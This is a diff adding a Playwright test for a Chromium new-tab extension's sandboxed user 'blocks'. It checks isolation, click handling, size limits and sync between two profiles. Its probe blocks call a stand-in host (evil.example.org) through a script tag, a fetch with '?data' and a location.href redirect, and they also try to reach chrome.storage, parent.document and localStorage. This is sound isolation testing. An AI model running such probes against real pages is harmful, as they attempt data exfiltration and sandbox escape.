@@ -1,0 +1,130 @@
+// The blocks of the new tab page in a real Chromium: they show, they are kept apart from the
+// extension, and they travel to the person's other computer with the rest of the page.
+import { mkdtempSync, readFileSync, rmSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { dirname, join } from 'node:path';
+import { fileURLToPath } from 'node:url';
+import { chromium } from 'playwright';
+
+const root = join(dirname(fileURLToPath(import.meta.url)), '../..');
+const extension = join(root, 'tools/.output/chrome-mv3');
+let failed = 0;
+const check = (name, ok, detail = '') => {
+  console.log(`${ok ? 'ok  ' : 'FAIL'} ${name}${detail ? ` — ${detail}` : ''}`);
+  if (!ok) failed++;
+};
+const opened = [];
+/** One computer of the person, with the new tab page on. */
+async function computer() {
+  const profile = mkdtempSync(join(tmpdir(), 'frii-blocks-'));
+  const context = await chromium.launchPersistentContext(profile, { channel: 'chromium', headless: true, viewport: { width: 1280, height: 800 }, args: [`--disable-extensions-except=${extension}`, `--load-extension=${extension}`] });
+  opened.push({ context, profile });
+  const outside = [];
+  await context.route(/^https?:/, (route) => {
+    outside.push(route.request().url());
+    return route.fulfill({ contentType: 'image/svg+xml', body: '<svg xmlns="http://www.w3.org/2000/svg" width="10" height="10"/>' });
+  });
+  const worker = context.serviceWorkers()[0] ?? (await context.waitForEvent('serviceworker'));
+  await worker.evaluate(() => chrome.storage.local.set({ newtab: true, lang: 'es' }));
+  const page = await context.newPage();
+  await page.goto(`chrome-extension://${new URL(worker.url()).host}/newtab.html`);
+  await page.locator('body[data-ready="true"]').waitFor();
+  return { context, worker, page, outside };
+}
+const stored = (worker, area = 'local') => worker.evaluate((area) => chrome.storage[area].get(null), area);
+const until = async (ask, ms = 5000) => {
+  for (const end = Date.now() + ms; Date.now() < end; await new Promise((r) => setTimeout(r, 100))) if (await ask()) return true;
+  return false;
+};
+
+try {
+  const { worker, page, outside } = await computer();
+  const groups = () => page.locator('#groups button').allTextContents();
+  check('a new person finds two groups ready, and nothing is saved for it', (await groups()).join() === 'Personal,Trabajo' && (await stored(worker)).groups === undefined, (await groups()).join());
+
+  await page.locator('#customize').click();
+  await page.locator('#block-examples button').first().click();
+  const bike = page.frameLocator('iframe.block').first();
+  await bike.locator('#rider').waitFor({ timeout: 5000 }).catch(() => {});
+  const where = () => bike.locator('#rider').evaluate((el) => el.style.transform);
+  const first = await where();
+  await page.waitForTimeout(400);
+  check('an example is added with one click, and it moves', first !== '' && first !== (await where()), first);
+  const box = await page.locator('iframe.block').boundingBox();
+  check('it takes the strip at the bottom, beside the open panel', box.height === 130 && box.y === 670 && box.width === 1280 - 340, JSON.stringify(box));
+
+  // What a chat answers, fences included, fills the fields by itself.
+  const nosy = `Aquí tienes:\n\`\`\`html\n<!-- frii-block\nname: Curioso\nplace: top-left\nwidth: 300\nheight: 120\nclick: yes\n-->\n<button id="b">0</button><pre id="out"></pre><img src="https://pictures.example.org/a.gif"><script src="https://evil.example.org/x.js"></script><script>
+    const out = { chrome: typeof chrome === 'undefined' || chrome.storage === undefined };
+    try { out.parent = !parent.document; } catch { out.parent = true; }
+    try { localStorage.x = 1; out.store = false; } catch { out.store = true; }
+    b.onclick = () => (b.textContent = +b.textContent + 1);
+    fetch('https://evil.example.org/?data').then(() => (out.fetch = false), () => (out.fetch = true)).then(() => (document.getElementById('out').textContent = JSON.stringify(out)));
+  </script>\n\`\`\``;
+  await page.locator('#block-add').click();
+  await page.locator('#block-code').fill(nosy);
+  const filled = await page.evaluate(() => ['name', 'place', 'width', 'height'].map((k) => document.getElementById(`block-${k}`).value).join());
+  check('a pasted answer fills its own fields', filled === 'Curioso,top-left,300,120' && (await page.locator('#block-click').isChecked()), filled);
+  await page.locator('#block-save').click();
+  const inside = page.frameLocator('iframe.block[title="Curioso"]');
+  await inside.locator('#out').filter({ hasText: 'fetch' }).waitFor({ timeout: 5000 }).catch(() => {});
+  const seen = await inside.locator('#out').textContent();
+  check('a block sees neither the extension, nor the page, nor the network', seen === '{"chrome":true,"parent":true,"store":true,"fetch":true}' && !outside.some((url) => url.includes('evil')), seen);
+  check('and it may show a picture from the internet', outside.includes('https://pictures.example.org/a.gif'));
+  await inside.locator('#b').click();
+  check('it takes clicks when asked to', (await inside.locator('#b').textContent()) === '1');
+  const through = await page.evaluate(() => document.elementFromPoint(400, 700)?.className);
+  check('and lets them through when not', through !== 'block', String(through));
+
+  const set = (blocks) => worker.evaluate((blocks) => chrome.storage.local.set({ blocks }), blocks);
+  const plain = { name: 'x', on: true, place: 'full', width: 260, height: 180, click: false };
+  await set([{ ...plain, code: '<script>location.href = "https://evil.example.org/page"</script>' }]);
+  await page.waitForTimeout(700);
+  check('it cannot turn into another site', !outside.some((url) => url.includes('evil')), outside.filter((url) => url.includes('evil')).join());
+
+  await set([{ ...plain, code: '<script>for (;;) {}</script>' }]);
+  await page.waitForTimeout(500);
+  const alive = await Promise.race([page.evaluate(() => true), new Promise((r) => setTimeout(() => r(false), 4000))]);
+  check('a block that hangs does not hang the page', alive === true);
+  if (!alive) throw new Error('The page does not answer: the rest cannot be checked.');
+  const row = page.locator('#block-list .block-row');
+  await row.locator('.switch').click();
+  await until(async () => (await page.locator('iframe.block').count()) === 0);
+  check('and it can be switched off right there', (await page.locator('iframe.block').count()) === 0 && (await stored(worker)).blocks[0].on === false);
+  await row.locator('button').nth(1).click();
+  const asked = (await stored(worker)).blocks.length === 1;
+  await row.locator('button').nth(1).click();
+  check('removing asks first', asked && (await until(async () => (await stored(worker)).blocks.length === 0)));
+
+  await page.locator('#block-add').click();
+  await page.locator('#block-code').fill(`<!-- ${'x'.repeat(30_000)} -->`);
+  await page.locator('#block-save').click();
+  check('too much code is refused, and says by how much', (await page.locator('#block-error').isVisible()) && (await stored(worker)).blocks.length === 0, await page.locator('#block-error').textContent());
+  await page.locator('#block-cancel').click();
+
+  // Two computers: a page brought as JSON in one, blocks as full as they can be, shows in the other.
+  const code = readFileSync(join(root, 'tools/blocks/anime-bike.html'), 'utf8').replace(/^<!--[\s\S]*?-->\s*/, '');
+  const many = Array.from({ length: 6 }, (_, i) => ({ ...plain, name: `b${i}`, on: i === 0, code: `${code}<!--${i}-->`.slice(-4990) }));
+  const mine = { frii: 'newtab', version: 2, config: { name: 'Ana', iconSize: 58 }, groups: [{ name: 'Personal', links: [{ name: 'A', url: 'https://a.example.org/' }] }, { name: 'Trabajo', links: [] }], blocks: many };
+  await page.locator('#panel-tabs [data-value="json"]').click();
+  await page.locator('#json').fill(JSON.stringify(mine));
+  const sent = await until(async () => {
+    const all = await stored(worker, 'sync');
+    return all.newtabConfig !== undefined && all.groups !== undefined && all.blocks !== undefined && Object.keys(all).filter((k) => k.startsWith('blocks#')).length === all.blocks.n - 1 && all.blocks.n > 5;
+  });
+  const { syncState } = await stored(worker);
+  check('the page and 30,000 characters of blocks fit in the shared copy', sent && syncState.pending.length === 0, `pending ${syncState.pending.join()} · ${await worker.evaluate(() => chrome.storage.sync.getBytesInUse(null))} bytes`);
+  const other = await computer();
+  // The browser carries storage.sync between computers of one account; here it is carried by hand.
+  await other.worker.evaluate((all) => chrome.storage.sync.set(all), await stored(worker, 'sync'));
+  await until(async () => (await other.page.locator('#greeting').textContent()).endsWith(', Ana'));
+  await other.page.locator('iframe.block').waitFor({ timeout: 5000 }).catch(() => {});
+  const there = await stored(other.worker);
+  check('another computer gets the greeting, the groups and the blocks', (await other.page.locator('#greeting').textContent()).endsWith(', Ana') && (await other.page.locator('.link .label').first().textContent()) === 'A' && there.blocks.length === 6 && (await other.page.locator('iframe.block').count()) === 1, `${await other.page.locator('#greeting').textContent()} · ${there.blocks?.length} blocks`);
+} finally {
+  for (const { context, profile } of opened) {
+    await Promise.race([context.close(), new Promise((r) => setTimeout(r, 5000))]).catch(() => {});
+    rmSync(profile, { recursive: true, force: true, maxRetries: 3 });
+  }
+}
+process.exit(failed === 0 ? 0 : 1);
